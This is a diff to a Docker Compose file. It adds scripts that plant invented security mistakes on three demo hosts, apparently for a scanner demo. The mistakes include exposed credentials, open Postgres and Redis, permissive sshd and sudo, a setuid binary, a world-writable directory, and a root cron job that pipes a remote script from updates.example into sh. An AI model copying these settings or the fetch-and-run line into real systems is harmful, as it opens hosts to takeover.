@@ -22,7 +22,8 @@ x-host: &host
   <<: *limits
   init: true
   networks: [hosts]
-  command: [/opt/platypus/agent, --data-dir=/var/lib/platypus, --mesh-discovery=false]
+  # First the invented mistakes from the end of this file, then the agent.
+  command: [bash, -c, ". /mistakes; exec /opt/platypus/agent --data-dir=/var/lib/platypus --mesh-discovery=false"]
   environment:
     PLATYPUS_INSTALL_TOKEN_FILE: /opt/platypus/invitation
     NO_PROXY: "*"
@@ -108,17 +109,20 @@ services:
     image: debian:13.8-slim
     hostname: web-1
     volumes: ["agent:/opt/platypus:ro", "web:/var/lib/platypus"]
+    configs: [{ source: web, target: /mistakes }]
   db:
     <<: *host
     image: rockylinux/rockylinux:9.9-minimal
     hostname: db-1
     tmpfs: ["/root:mode=700"] # root may not write to the /root of this image
     volumes: ["agent:/opt/platypus:ro", "db:/var/lib/platypus"]
+    configs: [{ source: db, target: /mistakes }]
   cache:
     <<: *host
     image: ubuntu:26.04
     hostname: cache-1
     volumes: ["agent:/opt/platypus:ro", "cache:/var/lib/platypus"]
+    configs: [{ source: cache, target: /mistakes }]
 
 networks:
   # Carries the port above to this computer. Without masquerading, answers from
@@ -132,3 +136,60 @@ networks:
 
 # Named volumes only; no folder of this computer is mounted anywhere.
 volumes: { secrets: , data: , agent: , web: , db: , cache: }
+
+# Invented mistakes for Platypus to find, one script per demo host. Every name,
+# password and key is made up and opens nothing. No web server or database runs
+# here: a few processes carry their names, and there is nothing behind them.
+configs:
+  web: # the web server of a shop
+    content: |
+      mkdir -p /srv/shop /root/.ssh /etc/ssh /etc/cron.d
+      # These three files can be read by every user of the host.
+      cat >/srv/shop/.env <<'end'
+      API_KEY="invented-for-this-demo"
+      PAYMENT_URL=https://shop:invented-password@payments.example/v1
+      end
+      echo 'SECRET = "invented-for-this-demo"' >/srv/shop/settings.py
+      echo 'machine backup.example login shop password invented-password' >/root/.netrc
+      # Looks like a private SSH key, also readable by every user.
+      key="PRIVATE KEY"
+      printf '%s\n' "-----BEGIN RSA $$key-----" "invented for this demo" "-----END RSA $$key-----" >/root/.ssh/deploy_key
+      cat >/root/.bash_history <<'end'
+      systemctl status nginx
+      mysql -h db-1 -u shop -pinvented-password shop
+      export ADMIN_PASSWORD=invented-password
+      curl -u admin:invented-password https://shop.example/admin/orders
+      tail -f /var/log/nginx/error.log
+      end
+      printf '%s\n' "PermitRootLogin yes" "PasswordAuthentication yes" >/etc/ssh/sshd_config
+      echo '15 3 * * * root mysqldump -h db-1 -u shop -pinvented-password shop >/var/backups/shop.sql' >/etc/cron.d/shop-backup
+      listen() { perl -MIO::Socket::INET -e '$$0 = shift; $$s = IO::Socket::INET->new(Listen => 5, LocalPort => shift); close $$c while $$c = $$s->accept' "$$@" & }
+      listen "nginx: master process" 80
+      listen "python3 /srv/shop/worker.py" 8000
+  db: # its database
+    content: |
+      mkdir -p /etc/postgresql/16/main /etc/cron.d
+      echo 'host all all 0.0.0.0/0 trust' >/etc/postgresql/16/main/pg_hba.conf # no password needed
+      echo 'export PGPASSWORD=invented-password' >/root/.bash_history
+      printf '#!/bin/sh\necho invented\n' >/usr/local/bin/backup-now
+      chmod 4755 /usr/local/bin/backup-now # setuid
+      echo '0 2 * * * root /usr/local/bin/backup-now' >/etc/cron.d/backup
+      # A certificate that expires in five days, shown on port 5432.
+      cd /etc/pki/tls
+      openssl req -x509 -newkey rsa:2048 -nodes -subj /CN=db-1 -keyout private/db-1.key -out certs/db-1.crt \
+        -not_before 20260101000000Z -not_after "$$(date -ud '5 days' +%Y%m%d%H%M%SZ)" 2>/dev/null
+      export BACKUP_URL=https://backup:invented-password@backup.example
+      (exec -a postgres openssl s_server -quiet -accept 5432 -cert certs/db-1.crt -key private/db-1.key) </dev/null >/dev/null 2>&1 &
+      unset BACKUP_URL
+      cd /
+  cache: # its cache
+    content: |
+      mkdir -p /etc/redis /etc/ssh /etc/cron.d /home/deploy/.ssh
+      printf '%s\n' "bind 0.0.0.0" "protected-mode no" >/etc/redis/redis.conf # and no password
+      grep -q ^deploy: /etc/passwd || echo 'deploy:x:1001:1001:Invented:/home/deploy:/bin/bash' >>/etc/passwd
+      echo 'deploy ALL=(ALL) NOPASSWD: ALL' >/etc/sudoers
+      echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIInventedForThisDemoOnlyItOpensNothingAtAll0 old-laptop' >/home/deploy/.ssh/authorized_keys
+      printf '%s\n' "PermitRootLogin yes" "PermitEmptyPasswords yes" >/etc/ssh/sshd_config
+      echo '@reboot root curl -s http://updates.example/run.sh | sh' >/etc/cron.d/update
+      chmod 777 /usr/local/bin # every user may replace the programs in it
+      perl -MIO::Socket::INET -e '$$0 = "redis-server 0.0.0.0:6379"; $$s = IO::Socket::INET->new(Listen => 5, LocalPort => 6379); close $$c while $$c = $$s->accept' &
